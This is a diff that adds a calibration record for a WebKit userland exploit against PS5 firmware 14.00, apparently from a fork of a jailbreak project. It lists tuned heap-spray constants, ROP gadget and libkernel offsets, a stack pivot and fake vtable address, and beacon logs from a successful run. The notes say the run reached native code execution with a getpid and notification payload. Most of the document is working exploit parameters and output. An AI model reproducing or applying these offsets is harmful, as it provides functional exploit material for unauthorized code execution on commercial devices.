@@ -1,0 +1,122 @@
+PS5 14.00 WebKit Exploit - Working Calibration
+================================================
+
+SUCCESS: "Galberik Userland" notification displayed on PS5
+VERDICT: 148 (getpid result)
+
+Date: 2026-11-28
+Host: Linux (sudo python3 host.py)
+Target: PS5 firmware 14.00 (Neko.1400 WebKit)
+
+---
+
+WORKING CALIBRATION (document/en/ps5/src/firmware/calibration/14.00.js)
+-----------------------------------------------------------------------
+
+const GEOMETRY = {
+  firmware: '14.00',
+  calibrated: true,
+  early_string_index: 1510,
+  early_dash_index: 1510,
+  stage_bias_cells: 11,
+  winner_anchor: 41,
+  expected: null,
+};
+
+---
+
+WORKING OFFSETS (document/en/ps5/src/firmware/offsets/14.00.js)
+-----------------------------------------------------------------
+
+const OFFSETS = {
+  firmware: '14.00',
+  calibrated: true,
+
+  // WebKit (shared 14.00/14.10, Neko.1400)
+  wk_client_ap: 0x324db28,
+  wk_function_ap: 0x3145ab0,
+  wk_function_slot2: 0x7e0b60,
+  wk_fake_client_vtable: 0x324d8a0,
+  wk_pivot: 0x2ab821e,
+  wk_capture: 0x2ab81fb,
+  wk_ret: 0x1750,
+  wk_pop_rax_ret: 0x3c71e,
+  wk_pop_rdi_ret: 0x288b2,
+  wk_pop_rsi_ret: 0x1ee7a,
+  wk_pop_rdx_ret: 0x29420c,
+  wk_pop_rcx_ret: 0x80537,
+  wk_pop_r8_ret: 0x8ce1c,
+  wk_pop_r9_ret: 0x80536,
+  wk_store_rax_ret: 0x385af,
+  wk_pop_rsp_ret: 0xa1488,
+  wk_errno_got: 0x3352240,
+  wk_strerror_got: 0x3352260,
+
+  // libkernel (14.00 specific)
+  lk_errno: 0xf890,
+  lk_close: 0x1c500,
+  lk_notify: 0x49a0,
+  lc_strerror: 0x0,
+};
+
+---
+
+EXPLOIT CONSTANTS (document/en/ps5/src/webkit/arw.js)
+-------------------------------------------------------
+
+const FACE_CARRIER_COUNT = 2000;
+const STREAM_PAIR_COUNT = 1700;
+const STRING_CHAR_COUNT = 60;
+
+---
+
+NATIVE STAGE CONSTANTS (document/en/ps5/src/native/boot.js)
+------------------------------------------------------------
+
+const STAGE_SIZE = 0x20000;       // 128 KB
+const STAGE_READ_TEST = 0x8000;
+const RESULT_OFF = 0xc000;
+
+---
+
+KEY BEACONS FROM SUCCESSFUL RUN
+-------------------------------
+
+BOOT: pairs=1700|faceSpray=2000|earlyStringIdx=1510|earlyDashIdx=1510|stageBiasCells=11
+SETUP: getterPairs=1700|thenStages=12|postChecks=72
+SCAN_ENTER: faceSpray=2000|strings=1700|copies=1700|stages=12
+WINNER: idx=40|tableOff=0x33f0|stringIdx=1517|dashIdx=1517
+STRING_SCAN: hits=1|idx=1517|off=28
+SPLIT_TARGET: branch=string|calIndex=1517|chunk=0x1001a00000
+STAGE_VALIDATE: checks=72
+PACKED_SELF_READ: weakTarget=0x1001ad76c0|backing=0x100027a640|packedRestored=1
+READER: client=0x100015c3c8|module=0x80926c000
+STAGE_LOCATED: table=0x1001dce9f0|signature=1
+ROUNDTRIP_GATE: exact=1
+PIVOT_POST: pivot=0x7ef1066b8|result=0x9400000000|delta=0
+SETTER_RETURN: returned=1 (3 passes)
+POC: ret=0
+VERDICT: 148
+
+---
+
+RUNTIME INDEX CALCULATION
+-------------------------
+
+winner_delta = early_winner - WINNER_ANCHOR = 40 - 41 = -1
+table_shift  = 6  (from tableOff=0x33f0, target 0x3850)
+
+runtime_string_index = EARLY_STRING_INDEX - winner_delta + table_shift
+                     = 1510 - (-1) + 6
+                     = 1517  ✓ (matches STRING_SCAN hit)
+
+---
+
+NOTES
+-----
+
+- Upstream repo (Andrew-dll/galberik-userland) marks 14.00 as "tested on device"
+- Local fork required one fix: early_string_index 1509 → 1510
+- early_dash_index=1510 was not tested this run (string path taken)
+- No OOM with upstream constants (2000 carriers, 1700 pairs, 128KB stage)
+- Payload: getpid + sceKernelSendNotificationRequest("Galberik Userland. @Andriushkajs")
